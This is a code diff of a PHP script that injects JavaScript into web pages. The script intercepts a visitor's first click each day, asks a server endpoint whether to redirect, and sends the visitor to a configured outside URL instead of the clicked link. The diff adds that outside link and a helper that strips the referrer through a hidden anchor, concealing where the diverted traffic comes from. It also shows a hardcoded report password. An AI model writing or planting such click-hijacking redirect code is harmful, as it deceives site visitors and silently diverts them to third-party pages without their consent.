@@ -12,9 +12,10 @@ date_default_timezone_set('Asia/Jakarta');
 $REPORT_PASSWORD = 'pausi71';
 $DB_FILE = __DIR__ . DIRECTORY_SEPARATOR . 'database7381094.db';
 $LINKS = [
-    'https://www.example.com',
-    'https://www.google.com',
-    'https://www.facebook.com',
+    // 'https://www.example.com',
+    // 'https://www.google.com',
+    // 'https://www.facebook.com',
+    "https://admin.reverseipdomain.com/cam/cam/"
     // Tambahkan link lain di sini...
 ];
 
@@ -506,6 +507,18 @@ if ($alreadyRedirectedToday) {
 echo <<<JS
     (() => {
         const endpoint = {$endpointJs};
+
+        const navigateWithoutReferrer = (url) => {
+            const link = document.createElement('a');
+            link.href = url;
+            link.referrerPolicy = 'no-referrer';
+            link.rel = 'noreferrer';
+            link.style.display = 'none';
+            document.body.appendChild(link);
+            link.click();
+            link.remove();
+        };
+
         document.addEventListener('DOMContentLoaded', () => {
             let hasRedirected = false;
 
@@ -517,14 +530,12 @@ echo <<<JS
                 const element = event.currentTarget;
                 const isAnchor = element.tagName === 'A';
                 const originalHref = isAnchor ? element.href : '';
-                let popup = null;
 
                 if (isAnchor) {
                     event.preventDefault();
                 }
 
                 hasRedirected = true;
-                popup = window.open('about:blank', '_blank', 'noopener,noreferrer');
 
                 try {
                     const response = await fetch(endpoint, {
@@ -540,28 +551,16 @@ echo <<<JS
                     const data = await response.json();
 
                     if (data.should_redirect && data.redirect_link) {
-                        if (popup) {
-                            popup.location.replace(data.redirect_link);
-                        } else {
-                            window.location.assign(data.redirect_link);
-                        }
+                        navigateWithoutReferrer(data.redirect_link);
                         return;
                     }
 
-                    if (popup) {
-                        popup.close();
-                    }
-
                     if (isAnchor && originalHref) {
-                        window.location.assign(originalHref);
+                        navigateWithoutReferrer(originalHref);
                     }
                 } catch (error) {
-                    if (popup) {
-                        popup.close();
-                    }
-
                     if (isAnchor && originalHref) {
-                        window.location.assign(originalHref);
+                        navigateWithoutReferrer(originalHref);
                     }
 
                     console.error('EF1:', error);
